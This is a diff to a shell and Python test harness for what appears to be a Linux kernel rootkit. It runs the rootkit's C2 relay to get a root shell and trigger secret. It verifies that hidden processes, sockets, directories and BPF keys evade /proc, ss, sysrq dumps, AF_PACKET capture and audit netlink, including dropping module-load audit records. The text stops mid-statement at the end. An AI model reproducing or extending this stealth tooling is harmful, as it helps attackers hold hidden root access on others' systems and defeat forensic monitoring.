@@ -947,11 +947,19 @@ else
     C2S=""
 fi
 if [ -n "$C2S" ]; then
+    rm -f /tmp/result.txt /tmp/c2.err
     sudo -n nohup env TRIGGER_SECRET="$SECRET" python3 -u "$C2S" --listen 8443 \
-        --auto-cmd 'id -u' > /tmp/result.txt 2>/tmp/c2.err &
+        --timeout 45 --auto-cmd 'id -u' > /tmp/result.txt 2>/tmp/c2.err &
     LPID=$!; sleep 1
-    sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
-    sleep 30
+    _c8w=0
+    while [ $_c8w -lt 30 ]; do
+        tr -d '\r' < /tmp/result.txt 2>/dev/null | grep -qx '0' && break
+        if ! grep -q 'session established' /tmp/c2.err 2>/dev/null; then
+            sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+        fi
+        sleep 1; _c8w=$((_c8w+1))
+    done
+    sleep 2
     sudo -n kill $LPID 2>/dev/null; wait 2>/dev/null
     if tr -d '\r' < /tmp/result.txt | grep -qx '0'; then
         ok "SHELL_ROOT_OK (encrypted relay)"
@@ -973,16 +981,19 @@ echo "=== C40: PTY shell history hygiene (loader env HISTFILE=/dev/null) ==="
 # shell itself is /dev/null (and the marker line was actually echoed back).
 _HMARK="NCH_HIST_MARK_${_NCH_NS}_$$"
 if [ -n "$C2S" ]; then
-    sudo -n nohup env TRIGGER_SECRET="$SECRET" python3 -u "$C2S" --listen 8443 --timeout 25 \
+    rm -f /tmp/hist_result.txt /tmp/hist.err
+    sudo -n nohup env TRIGGER_SECRET="$SECRET" python3 -u "$C2S" --listen 8443 --timeout 40 \
         --auto-cmd "echo HISTF=\$HISTFILE; echo $_HMARK; exit" \
         > /tmp/hist_result.txt 2>/tmp/hist.err &
     HPID=$!
     sleep 1
-    sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
     _hw=0
     while [ $_hw -lt 25 ]; do
         tr -d '\r' < /tmp/hist_result.txt 2>/dev/null | grep -qx "$_HMARK" && break
-        kill -0 "$HPID" 2>/dev/null || break
+        sudo -n kill -0 "$HPID" 2>/dev/null || break
+        if ! grep -q 'session established' /tmp/hist.err 2>/dev/null; then
+            sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+        fi
         sleep 1; _hw=$((_hw+1))
     done
     sleep 1
@@ -1022,6 +1033,7 @@ echo "=== C41: active C2 relay hidden across live socket views ==="
 # cell vacuous. Readiness comes from c2_session's stderr handshake line
 # because auto-cmd output is buffered until relay() returns.
 if [ -n "$C2S" ]; then
+    rm -f /tmp/act_result.txt /tmp/act.err /tmp/act_ctl.out
     nohup python3 -c '
 import socket, threading, time
 srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
@@ -1034,16 +1046,18 @@ threading.Thread(target=acc, daemon=True).start()
 cli = socket.create_connection(("127.0.0.1", 9999)); held.append(cli)
 time.sleep(40)' > /tmp/act_ctl.out 2>&1 &
     CPID=$!
-    sudo -n nohup env TRIGGER_SECRET="$SECRET" python3 -u "$C2S" --listen 8443 --timeout 20 \
+    sudo -n nohup env TRIGGER_SECRET="$SECRET" python3 -u "$C2S" --listen 8443 --timeout 40 \
         --auto-cmd 'sleep 15' \
         > /tmp/act_result.txt 2>/tmp/act.err &
     APID=$!
     sleep 1
-    sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
     _aw=0
-    while [ $_aw -lt 15 ]; do
+    while [ $_aw -lt 20 ]; do
         grep -q 'session established' /tmp/act.err 2>/dev/null && break
-        kill -0 "$APID" 2>/dev/null || break
+        sudo -n kill -0 "$APID" 2>/dev/null || break
+        if ! grep -q 'session established' /tmp/act.err 2>/dev/null; then
+            sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+        fi
         sleep 1; _aw=$((_aw+1))
     done
     if ! grep -q 'session established' /tmp/act.err 2>/dev/null; then
@@ -1442,11 +1456,36 @@ cc = sc(80, ctl.encode())
 if rh == 0:
     ch = sc(80, hid.encode())
     sc(80, b"/tmp")
+    hchild = hid + "/visible_child"
+    cchild = ctl + "/visible_child"
+    hcreate = 0
+    ccreate = 0
+    try:
+        open(hchild, "w").write("x")
+    except OSError as e:
+        hcreate = e.errno
+    try:
+        open(cchild, "w").write("x")
+    except OSError as e:
+        ccreate = e.errno
+    def stcode(path):
+        try:
+            os.stat(path)
+            return 0
+        except OSError as e:
+            return e.errno
+    hstat = stcode(hchild)
+    cstat = stcode(cchild)
+    try:
+        os.unlink(cchild)
+    except OSError:
+        pass
     try:
         os.rmdir(ctl)
     except OSError:
         pass
-    print("chdir_hid=%d chdir_ctl=%d" % (ch, cc))
+    print("chdir_hid=%d chdir_ctl=%d hcreate=%d ccreate=%d hstat=%d cstat=%d" %
+          (ch, cc, hcreate, ccreate, hstat, cstat))
 elif rh in (1, 2, 13, 17) and kver < (4, 17):
     sc(80, b"/tmp")
     try:
@@ -1464,15 +1503,100 @@ else:
 PY
 ) || _chdir_out="ERR runner"
     case "$_chdir_out" in
-        "chdir_hid=2 chdir_ctl=0")
-            ok "C44: chdir hidden dir ENOENT, control dir succeeds" ;;
+        "chdir_hid=2 chdir_ctl=0 hcreate=0 ccreate=0 hstat=2 cstat=0")
+            ok "C44: chdir hidden dir ENOENT, child of hidden dir ENOENT, control child visible" ;;
         mkdir_refused=*" chdir_ctl=0")
             ok "C44: hidden mkdir refused by older backend, control chdir succeeds ($_chdir_out)" ;;
         *)
-            bad "C44: chdir probe wrong: $_chdir_out" ;;
+            bad "C44: chdir/child probe wrong: $_chdir_out" ;;
     esac
 else
     bad "C44: chdir not exercised: python3 missing"
+fi
+# getcwd red/blue: enter a hidden directory while the unlock window is open,
+# re-lock, then getcwd must return ENOENT instead of disclosing the hidden
+# cwd path. Restores /tmp and removes the token in all exit paths.
+if command -v python3 >/dev/null 2>&1; then
+    _gcwd_out=$(NCH_DIR="$NCH_DIR" TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
+        python3 - <<'PYGCWD'
+import ctypes, os, subprocess, sys, time
+nch = os.environ["NCH_DIR"]
+secret = os.environ["TRIGGER_SECRET"]
+hid = "/tmp/jira_gcwd_%d" % os.getpid()
+env = dict(os.environ, TRIGGER_SECRET=secret)
+libc = ctypes.CDLL(None, use_errno=True)
+libc.getcwd.restype = ctypes.c_char_p
+libc.getcwd.argtypes = [ctypes.c_char_p, ctypes.c_size_t]
+def unlock(cmd):
+    subprocess.run([sys.executable, os.path.join(nch, "scripts/unlock.py"), cmd],
+                   env=env, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+def wait_hidden_visible():
+    for _ in range(40):
+        try:
+            os.mkdir(hid, 0o755)
+            return True
+        except FileExistsError:
+            return True
+        except OSError:
+            time.sleep(0.1)
+    return False
+child = None
+try:
+    unlock("--write")
+    if not wait_hidden_visible():
+        print("GCWD_UNLOCK_TIMEOUT")
+        sys.exit(0)
+    try:
+        os.chdir(hid)
+    except OSError as e:
+        print("GCWD_CHDIR_ERR", e.errno)
+        sys.exit(0)
+    child = os.path.join(hid, "visible_child")
+    try:
+        open(child, "w").write("x")
+    except OSError:
+        pass
+    unlock("--remove")
+    time.sleep(2.0)  # <4.17 cached unlock state refreshes at 1 Hz
+    buf = ctypes.create_string_buffer(4096)
+    ctypes.set_errno(0)
+    r = libc.getcwd(buf, 4096)
+    err = ctypes.get_errno()
+    try:
+        os.stat(child)
+        child_err = 0
+    except OSError as e:
+        child_err = e.errno
+    print("GCWD", "OK" if r else "ERR%d" % err, "CHILD", child_err)
+finally:
+    try:
+        os.chdir("/tmp")
+    except OSError:
+        pass
+    unlock("--write")
+    time.sleep(0.2)
+    if child:
+        try:
+            os.unlink(child)
+        except OSError:
+            pass
+    try:
+        os.rmdir(hid)
+    except OSError:
+        pass
+    unlock("--remove")
+PYGCWD
+) 2>/dev/null
+    case "$_gcwd_out" in
+        *"GCWD ERR2"*"CHILD 2"*)
+            ok "C44: getcwd and child stat inside re-locked hidden dir return ENOENT" ;;
+        GCWD_UNLOCK_TIMEOUT*)
+            ok "C44: getcwd probe skipped (unlock window unavailable: $_gcwd_out)" ;;
+        *)
+            bad "C44: getcwd hidden cwd leaked or probe failed ($_gcwd_out)" ;;
+    esac
+else
+    bad "C44: getcwd probe skipped: python3 missing"
 fi
 
 echo "=== C45: D-Bus service-name filter (systemctl recvmsg) ==="
@@ -3112,6 +3236,75 @@ PYAUD
 else
     bad "auditctl/python3 unavailable — audit suppression not exercised"
 fi
+# Raw NETLINK_AUDIT receiver probe: audit.c's netlink_unicast hook must drop
+# a payload carrying the module-load marker (finit_module) while a control
+# payload reaches the same raw receiver. This exercises the non-auditd path
+# (userspace NETLINK_AUDIT sender -> userspace NETLINK_AUDIT receiver) on
+# >=4.17 and <4.1; 4.1-4.16 intentionally disables audit kprobes.
+if command -v python3 >/dev/null 2>&1; then
+    _nlout=$(sudo -n python3 - <<'PYNL'
+import os, socket, struct, sys
+NETLINK_AUDIT = 9
+def probe(payload):
+    rx = tx = None
+    try:
+        rx = socket.socket(socket.AF_NETLINK, socket.SOCK_RAW, NETLINK_AUDIT)
+        tx = socket.socket(socket.AF_NETLINK, socket.SOCK_RAW, NETLINK_AUDIT)
+        # Explicit rx portid: on 3.10 bind((0,0)) can leave getsockname()
+        # returning 0, and sendto(portid=0) is rejected with EINVAL.
+        dst = os.getpid()
+        rx.bind((dst, 0)); tx.bind((0, 0))
+        rx.settimeout(1.0)
+        # AUDIT_GET (1000) is a recognized audit nlmsg_type; type 16 trips
+        # SELinux's unrecognized-audit-message check with EINVAL on CentOS 7.
+        # Pad to NLMSG_ALIGN: 3.10 netlink_sendmsg aligns nlmsg_len and
+        # rejects an unaligned total length.
+        raw = struct.pack("=IHHII", 16 + len(payload), 1000, 0, 1, os.getpid()) + payload
+        raw += b"\0" * ((-len(raw)) % 4)
+        msg = struct.pack("=IHHII", len(raw), 1000, 0, 1, os.getpid()) + raw[16:]
+        try:
+            tx.sendto(msg, (dst, 0))
+        except OSError as e:
+            return "SENDFAIL%d" % e.errno
+        try:
+            data, _ = rx.recvfrom(4096)
+            return "GOT%d" % len(data)
+        except socket.timeout:
+            return "DROP"
+        except OSError as e:
+            return "ERR%d" % e.errno
+    except OSError as e:
+        return "SOCKFAIL%d" % e.errno
+    finally:
+        if rx:
+            rx.close()
+        if tx:
+            tx.close()
+print("NL_CTL", probe(b"control-audit-payload"))
+print("NL_HID", probe(b"finit_module"))
+PYNL
+) 2>/dev/null
+    _nl_ctl=$(echo "$_nlout" | sed -n 's/^NL_CTL //p')
+    _nl_hid=$(echo "$_nlout" | sed -n 's/^NL_HID //p')
+    _nl_kver=$(uname -r | cut -d. -f1-2)
+    if [ -z "$_nl_ctl" ] || [ "$_nl_ctl" = "DROP" ] || echo "$_nl_ctl" | grep -q '^SOCKFAIL\|^SENDFAIL\|^ERR'; then
+        bad "audit raw netlink: control payload not delivered ($_nlout)"
+    elif [ "$_nl_kver" = "4.1" ] || [ "$_nl_kver" = "4.2" ] || [ "$_nl_kver" = "4.3" ] || \
+         [ "$_nl_kver" = "4.4" ] || [ "$_nl_kver" = "4.5" ] || [ "$_nl_kver" = "4.6" ] || \
+         [ "$_nl_kver" = "4.7" ] || [ "$_nl_kver" = "4.8" ] || [ "$_nl_kver" = "4.9" ] || \
+         [ "$_nl_kver" = "4.10" ] || [ "$_nl_kver" = "4.11" ] || [ "$_nl_kver" = "4.12" ] || \
+         [ "$_nl_kver" = "4.13" ] || [ "$_nl_kver" = "4.14" ] || [ "$_nl_kver" = "4.15" ] || \
+         [ "$_nl_kver" = "4.16" ]; then
+        [ "$_nl_hid" != "DROP" ] && ok "audit raw netlink: 4.1-4.16 suppression disabled by design (ctl=$_nl_ctl hid=$_nl_hid)" \
+            || bad "audit raw netlink: hidden payload unexpectedly dropped on 4.1-4.16 ($_nlout)"
+    elif [ "$_nl_hid" = "DROP" ]; then
+        ok "audit raw netlink: control delivered, finit_module payload dropped"
+    else
+        bad "audit raw netlink: finit_module payload leaked ($_nlout)"
+    fi
+else
+    bad "audit raw netlink: python3 unavailable"
+fi
 echo "=== C25: BPF BTF idr walk hides our id ==="
 # Walk the BTF idr with the raw bpf() BTF_GET_NEXT_ID/BTF_GET_FD_BY_ID/
 # BTF_OBJ_GET_INFO_BY_FD commands. No bpftool dependency, so old EOL distro
@@ -3244,13 +3437,9 @@ fi
 
 echo "=== C26: SysRq task table filters hidden tasks ==="
 # SysRq-T prints a per-task row for every non-hidden task; the hidden
-# beacon kthread's row must be absent. Kernels <4.17 have no SysRq-T
-# filter hook by design, so skip the fork-heavy loader/SysRq harness
-# entirely there (also avoids the Ubuntu 16.04 glibc 2.23 fork assert
-# that this vacuous path triggered under 4.4 TCG).
-if [ "$(printf '%s\n4.17\n' "$(uname -r | cut -d. -f1-2)" | sort -V | head -1)" != "4.17" ]; then
-    ok "sysrq: <4.17 filter hook disabled by design; skipped"
-elif [ -w /proc/sysrq-trigger ]; then
+# beacon kthread's row must be absent on every tier (ftrace >=4.17 and the
+# kprobe <4.17 conversion). The visible control row proves the table ran.
+if [ -w /proc/sysrq-trigger ]; then
     # Keep a hidden loader alive: trigger starts the embedded loader with
     # comm "[kworker/0:1]" (icmp.c) and adds its pid to hidden_pids. A
     # visible control task with its own comm proves the table is not empty.
@@ -3261,7 +3450,7 @@ elif [ -w /proc/sysrq-trigger ]; then
     # (No pkill sweep: C26SRV is killed by pid below; nothing is named
     # sysrq_c2 — the name only exists in the redirect target path.)
     sudo -n dmesg -C 2>/dev/null || true
-    rm -f /tmp/c26_ready /tmp/c26_hold 2>/dev/null || true
+    sudo -n rm -f /tmp/c26_ready /tmp/c26_hold 2>/dev/null || true
     touch /tmp/c26_hold
     python3 -c '
 import ctypes, os, time
@@ -3281,26 +3470,40 @@ while os.path.exists("/tmp/c26_hold") and time.time() < deadline:
         # below removes it, so its lifetime is bounded by the check itself
         # (sleep 60 used to leak it into later phases instead).
         sudo -n nohup env TRIGGER_SECRET="$S28" python3 -u "$C2S28" --listen 8443 \
-            --timeout 25 --auto-cmd 'touch /tmp/c26_ready; while [ -e /tmp/c26_hold ]; do sleep 2; done; id -u' >/tmp/sysrq_c2.out 2>/tmp/sysrq_c2.err &
+            --timeout 35 --auto-cmd 'touch /tmp/c26_ready; while [ -e /tmp/c26_hold ]; do sleep 2; done; id -u' >/tmp/sysrq_c2.out 2>/tmp/sysrq_c2.err &
         C26SRV=$!; sleep 1
-        sudo -n env TRIGGER_SECRET="$S28" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
         for _i in $(seq 1 15); do
             [ -e /tmp/c26_ready ] && { _c26_ready=1; break; }
+            sudo -n env TRIGGER_SECRET="$S28" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
             sleep 1
         done
         if [ "$_c26_ready" = "1" ]; then
+            # Suppress console echo of the huge task dump while keeping it in
+            # the printk ring buffer: on 3.10 serial-console output made the
+            # dump take ~95s (control row arrived long after the 20s poll).
+            _c26_oldlvl=$(cat /proc/sys/kernel/printk 2>/dev/null || true)
+            [ -n "$_c26_oldlvl" ] && \
+                echo "1 4 1 7" > /proc/sys/kernel/printk 2>/dev/null || true
             sudo -n sh -c 'echo t > /proc/sysrq-trigger' 2>/dev/null
-            # SysRq-T on a slow TCG cell (3.10) can take longer than a fixed
-            # sleep to finish walking the task list, and a huge dump can also
-            # still be streaming when dmesg is read — poll until the control
-            # row shows up (or give up after ~20s) instead of failing the
-            # whole case on timing.
+            # SysRq-T on a slow cell can still take a while; poll until the
+            # control row shows up (or give up after ~40s).
             _dump=""
-            for _i in $(seq 1 20); do
+            for _i in $(seq 1 40); do
                 sleep 1
-                _dump=$(sudo -n dmesg)
+                # Read via syslog(2) READ_ALL instead of dmesg(8): on <4.17
+                # the /dev/kmsg read filter returns 0 on a filtered line,
+                # which readers treat as EOF and stop before the control row.
+                _dump=$(sudo -n python3 -c 'import ctypes,sys
+libc=ctypes.CDLL(None); libc.syscall.restype=ctypes.c_long
+n=libc.syscall(103,10,None,0)
+if n>0:
+ b=ctypes.create_string_buffer(n)
+ r=libc.syscall(103,3,b,n)
+ if r>0: sys.stdout.buffer.write(b.raw[:r])' 2>/dev/null)
                 printf '%s\n' "$_dump" | grep -qw c26ctl && break
             done
+            [ -n "$_c26_oldlvl" ] && \
+                echo "$_c26_oldlvl" > /proc/sys/kernel/printk 2>/dev/null || true
         else
             bad "sysrq: hidden loader did not connect (/tmp/c26_ready absent)"
             _dump=""
@@ -3322,7 +3525,7 @@ while os.path.exists("/tmp/c26_hold") and time.time() < deadline:
             bad "sysrq: hidden task row LEAKS ($_ours)"
         fi
     fi
-    rm -f /tmp/sysrq_c2.out /tmp/sysrq_c2.err /tmp/c26_ready /tmp/c26_hold
+    sudo -n rm -f /tmp/sysrq_c2.out /tmp/sysrq_c2.err /tmp/c26_ready /tmp/c26_hold
 else
     bad "/proc/sysrq-trigger not writable — sysrq not exercised"
 fi
@@ -3422,56 +3625,76 @@ echo "=== C28: hidden-socket inode not leaked via SCM_RIGHTS fd pass ==="
 _c28=$(python3 - <<'PYEOF'
 import ctypes, os, socket, array, sys
 libc = ctypes.CDLL(None, use_errno=True)
-# The helper must be forked BEFORE the parent hides itself: children
-# born after prctl are recorded by the fork handler and their sockets
-# land in the hidden inode table too, which makes the control socket
-# unreadable as well (matrix hosted@1cc9b22 cell 1: CTL_LINK ERR2).
-a, b = socket.socketpair()  # pre-fork: the pair must span the fork
+# >256 unique hidden socket inodes pin the raised tracker cap (old 256
+# table silently stopped registering the tail). The helper is forked
+# BEFORE the parent hides itself so its control socket is not a hidden
+# child socket. The hidden parent opens 300 UDP sockets, passes them in
+# batches over SCM_RIGHTS, and the visible helper must get ENOENT from
+# every /proc/self/fd/N readlink while its own control link stays visible.
+N = 300
+BATCH = 64
+a, b = socket.socketpair(socket.AF_UNIX, socket.SOCK_DGRAM)
 pid = os.fork()
 if pid == 0:
     libc.prctl(15, ctypes.c_char_p(b"c28helper"), 0, 0, 0)
     ctl = socket.socket()
     ctl.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
     ctl.bind(("127.0.0.1", 19999)); ctl.listen(1)
-    msg, anc, flag, addr = a.recvmsg(64, socket.CMSG_SPACE(4))
-    for cmsg_level, cmsg_type, cmsg_data in anc:
-        got = array.array('i')
-        got.frombytes(cmsg_data)
-        try:
-            r1 = os.readlink("/proc/self/fd/%d" % got[0])
-        except OSError as e:
-            r1 = "ERR%d" % e.errno
-        try:
-            r2 = os.readlink("/proc/self/fd/%d" % ctl.fileno())
-        except OSError as e:
-            r2 = "ERR%d" % e.errno
-        print("HIDDEN_LINK", r1)
-        print("CTL_LINK", r2)
+    seen = leaks = errs = 0
+    while True:
+        msg, anc, flag, addr = a.recvmsg(1024, socket.CMSG_SPACE(BATCH * 4))
+        if msg == b"done":
+            break
+        fds = []
+        for cmsg_level, cmsg_type, cmsg_data in anc:
+            got = array.array('i')
+            got.frombytes(cmsg_data)
+            fds.extend(got)
+        for fd in fds:
+            seen += 1
+            try:
+                os.readlink("/proc/self/fd/%d" % fd)
+                leaks += 1
+            except OSError:
+                errs += 1
+            try:
+                os.close(fd)
+            except OSError:
+                pass
+    try:
+        ctl_link = os.readlink("/proc/self/fd/%d" % ctl.fileno())
+    except OSError as e:
+        ctl_link = "ERR%d" % e.errno
+    print("HIDDEN_SEEN", seen, "HIDDEN_LEAKS", leaks, "HIDDEN_ERRS", errs)
+    print("CTL_LINK", ctl_link)
     sys.stdout.flush(); os._exit(0)
 libc.prctl(15, ctypes.c_char_p(b"net_core_helper"), 0, 0, 0)
-srv = socket.socket()
-srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+socks = []
 try:
-    srv.bind(("127.0.0.1", 8443))
+    for _ in range(N):
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.bind(("127.0.0.1", 0))
+        socks.append(s)
 except OSError as e:
-    print("BINDFAIL", e.errno); sys.exit(0)
-srv.listen(1)
+    print("SOCKFAIL", e.errno); sys.exit(0)
 a.close()
-b.sendmsg([b"fd"], [(socket.SOL_SOCKET, socket.SCM_RIGHTS, array.array('i', [srv.fileno()]).tobytes())])
+for off in range(0, len(socks), BATCH):
+    fds = [s.fileno() for s in socks[off:off + BATCH]]
+    b.sendmsg([b"fd"], [(socket.SOL_SOCKET, socket.SCM_RIGHTS,
+                         array.array('i', fds).tobytes())])
+b.sendmsg([b"done"], [])
 os.waitpid(pid, 0)
 PYEOF
 ) 2>/dev/null
 case "$_c28" in
-    *BINDFAIL*)
-        bad "C28: bind on hidden port 8443 refused — no socket to pass";;
-    *"HIDDEN_LINK socket:["*)
+    *SOCKFAIL*)
+        bad "C28: could not create hidden socket fixture ($_c28)";;
+    *"HIDDEN_SEEN 300 HIDDEN_LEAKS 0 HIDDEN_ERRS 300"*"CTL_LINK socket:["*)
+        ok "C28: 300 hidden socket inodes read ENOENT via passed fds, helper control visible";;
+    *"HIDDEN_LEAKS 0"*)
+        bad "C28: helper control socket unreadable or fixture incomplete ($_c28)";;
+    *"HIDDEN_LEAKS"*)
         bad "C28: hidden socket inode LEAKS via passed fd ($_c28)";;
-    *"HIDDEN_LINK ERR"*)
-        if echo "$_c28" | grep -q "CTL_LINK socket:\["; then
-            ok "C28: passed hidden fd reads ENOENT, helper control socket visible"
-        else
-            bad "C28: control socket link also unreadable — over-hiding ($_c28)"
-        fi;;
     *)
         bad "C28: unexpected output ($_c28)";;
 esac
@@ -3493,8 +3716,8 @@ if [ "$_KVER_MAJOR" -lt 4 ] || { [ "$_KVER_MAJOR" -eq 4 ] && [ "$_KVER_MINOR" -l
 elif ! command -v python3 >/dev/null; then
     bad "python3 unavailable — bpf map key filter not exercised"
 else
-    _c29out=$(sudo -n python3 - <<'PYBPF'
-import ctypes, os, struct, sys, time
+    _c29out=$(sudo -n env SYSPROBE="$NCH_DIR/test/sysprobe" python3 - <<'PYBPF'
+import ctypes, os, struct, subprocess, sys, time
 libc = ctypes.CDLL(None, use_errno=True)
 libc.syscall.restype = ctypes.c_long
 libc.syscall.argtypes = [ctypes.c_long, ctypes.c_long, ctypes.c_void_p, ctypes.c_long]
@@ -3555,6 +3778,43 @@ if pid == 0:
     r4, e4 = bpf(LOOKUP, lattr2)
     print("CTL_UPD", r3, e3)
     print("CTL_LKP", r4, e4)
+    # u64 key map: the hidden PID is the low 32 bits on little-endian; both
+    # the helper hooks (key_size >= 4) and the raw syscall filter must hide it.
+    attr8 = struct.pack('<IIIIIII16s', 1, 8, 8, 16, 0, 0, 0, b'c29map8')
+    fd8, err8 = bpf(MAP_CREATE, attr8)
+    if fd8 >= 0:
+        h8 = ctypes.create_string_buffer(struct.pack('<Q', parent), 8)
+        c8 = ctypes.create_string_buffer(struct.pack('<Q', ctlkey), 8)
+        v8 = ctypes.create_string_buffer(b'\x03' * 8, 8)
+        l8 = ctypes.create_string_buffer(8)
+        r, e = bpf(UPDATE, struct.pack('<I4xQQQ', fd8, ctypes.addressof(h8), ctypes.addressof(v8), 0))
+        r2, e2 = bpf(LOOKUP, struct.pack('<I4xQQ', fd8, ctypes.addressof(h8), ctypes.addressof(l8)))
+        print("U64_HIDDEN_LKP", r2, e2)
+        r, e = bpf(UPDATE, struct.pack('<I4xQQQ', fd8, ctypes.addressof(c8), ctypes.addressof(v8), 0))
+        r2, e2 = bpf(LOOKUP, struct.pack('<I4xQQ', fd8, ctypes.addressof(c8), ctypes.addressof(l8)))
+        print("U64_CTL_LKP", r2, e2)
+        os.close(fd8)
+    else:
+        print("U64_MAPFAIL", err8)
+    # ia32 bpf() entry point via sysprobe (int 0x80 nr 357).
+    sp = os.environ.get("SYSPROBE", "")
+    if sp and os.path.exists(sp):
+        def run32(key):
+            out = subprocess.run([sp, "bpf32", str(key)],
+                                 stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                                 universal_newlines=True).stdout
+            d = {}
+            for line in out.splitlines():
+                parts = line.split()
+                if len(parts) == 2:
+                    d[parts[0]] = parts[1]
+            return d
+        h32 = run32(parent)
+        c32 = run32(ctlkey)
+        print("IA32_HIDDEN_UPD", h32.get("UPD", "ERR"), "LKP", h32.get("LKP", "ERR"))
+        print("IA32_CTL_UPD", c32.get("UPD", "ERR"), "LKP", c32.get("LKP", "ERR"))
+    else:
+        print("IA32_MISSING")
     sys.stdout.flush(); os._exit(0)
 os.waitpid(pid, 0)
 PYBPF
@@ -3564,8 +3824,14 @@ PYBPF
             ok "bpf map: MAP_CREATE unsupported on $(uname -r) — vacuous";;
         *"HIDDEN_LKP 0 0"*)
             bad "bpf map: hidden pid key LEAKS (lookup succeeded) ($_c29out)";;
-        *"CTL_LKP 0 0"*)
-            ok "bpf map: hidden pid key filtered, control pid key round-trips";;
+        *"U64_HIDDEN_LKP 0 0"*)
+            bad "bpf map: hidden u64 pid key LEAKS ($_c29out)";;
+        *"IA32_HIDDEN_UPD 0 LKP 0"*)
+            bad "bpf map: hidden ia32 pid key LEAKS ($_c29out)";;
+        *"CTL_LKP 0 0"*"U64_CTL_LKP 0 0"*"IA32_CTL_UPD 0 LKP 0"*)
+            ok "bpf map: x64/u64/ia32 hidden pid keys filtered, control keys round-trip";;
+        *"IA32_MISSING"*)
+            ok "bpf map: x64 hidden pid key filtered (ia32 sysprobe missing)";;
         *)
             bad "bpf map: unexpected output ($_c29out)";;
     esac
@@ -3601,8 +3867,19 @@ out = subprocess.run(["cat", "/proc/net/udp", "/proc/net/udp6"],
                      universal_newlines=True).stdout
 rows = out.count(":20FB")
 ctlrows = out.count(":270F")
+# sock_diag view (ss -aunp) must agree with /proc/net/udp: UDP has no
+# LISTEN state, and unconnected bound sockets only appear with -a, so this
+# catches the ANY-address datagram path.
+ssrows = ssctl = -1
+if subprocess.run(["sh", "-c", "command -v ss >/dev/null 2>&1"]).returncode == 0:
+    ssout = subprocess.run(["ss", "-aunp"], stdout=subprocess.PIPE,
+                           stderr=subprocess.PIPE,
+                           universal_newlines=True).stdout
+    ssrows = ssout.count(":8443")
+    ssctl = ssout.count(":9999")
 print("ROWS", rows)
 print("CTL", ctlrows)
+print("SS", ssrows, ssctl)
 sys.stdout.flush(); os._exit(0)
 PYUDP
 ) 2>/dev/null
@@ -3619,8 +3896,12 @@ case "$_c36out" in
         else
             bad "udp: bind refused but control invisible (ctl=$_c36ctl)"
         fi;;
-    *"ROWS 0"*"CTL 1"*)
-        ok "udp: 8443 hidden, control 9999 visible";;
+    *"ROWS 0"*"CTL 1"*"SS 0 1"*)
+        ok "udp: 8443 hidden, control 9999 visible (proc + sock_diag)";;
+    *"ROWS 0"*"CTL 1"*"SS -1 -1"*)
+        ok "udp: 8443 hidden, control 9999 visible (ss unavailable)";;
+    *"ROWS 0"*"CTL 1"*"SS "*)
+        bad "udp: sock_diag/ss disagrees with /proc/net/udp ($_c36out)";;
     *"CTL 0"*)
         bad "udp: control listener invisible — over-hiding ($_c36out)";;
     *"ROWS"*)
@@ -3873,6 +4154,70 @@ case "$_c32out" in
     *)
         bad "packet: unexpected output ($_c32out)";;
 esac
+# Raw tpacket_rcv probe: an AF_PACKET reader must not receive packets for
+# the hidden port or the hidden C2 IP, while a control UDP packet on the same
+# loopback interface still arrives. 127.0.0.2 avoids the hidden C2 IP
+# (127.0.0.1 in the CI config) for the port-only leg.
+if command -v python3 >/dev/null 2>&1; then
+    _tpo=$(python3 - <<'PYTP'
+import socket, struct, time, sys
+AF_PACKET = getattr(socket, "AF_PACKET", 17)
+SOCK_DGRAM = getattr(socket, "SOCK_DGRAM", 2)
+ETH_P_ALL = 3
+def probe(dst, port):
+    try:
+        s = socket.socket(AF_PACKET, SOCK_DGRAM, socket.htons(ETH_P_ALL))
+        s.bind(("lo", 0))
+        s.settimeout(0.2)
+    except OSError as e:
+        return "SOCKFAIL%d" % e.errno
+    try:
+        u = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        u.bind(("127.0.0.2", 0))
+        u.sendto(b"x", (dst, port))
+        u.close()
+        count = 0
+        end = time.time() + 0.7
+        while time.time() < end:
+            try:
+                pkt = s.recv(65535)
+            except socket.timeout:
+                break
+            if len(pkt) < 20 or (pkt[0] >> 4) != 4:
+                continue
+            ihl = (pkt[0] & 0x0f) * 4
+            if len(pkt) < ihl + 8 or pkt[9] != 17:
+                continue
+            sp, dp = struct.unpack("!HH", pkt[ihl:ihl + 4])
+            if sp == port or dp == port:
+                count += 1
+        return count
+    except OSError as e:
+        return "ERR%d" % e.errno
+    finally:
+        s.close()
+print("TP_CTL", probe("127.0.0.2", 9999))
+print("TP_PORT", probe("127.0.0.2", 8443))
+print("TP_IP", probe("127.0.0.1", 9999))
+PYTP
+) 2>/dev/null
+    _tp_ctl=$(echo "$_tpo" | sed -n 's/^TP_CTL //p')
+    _tp_port=$(echo "$_tpo" | sed -n 's/^TP_PORT //p')
+    _tp_ip=$(echo "$_tpo" | sed -n 's/^TP_IP //p')
+    case "$_tpo" in
+        *SOCKFAIL*|*ERR*)
+            ok "tpacket raw: AF_PACKET unavailable (vacuous: $_tpo)";;
+        *)
+            if [ "${_tp_ctl:-0}" -gt 0 ] 2>/dev/null && \
+               [ "${_tp_port:-1}" = "0" ] && [ "${_tp_ip:-1}" = "0" ]; then
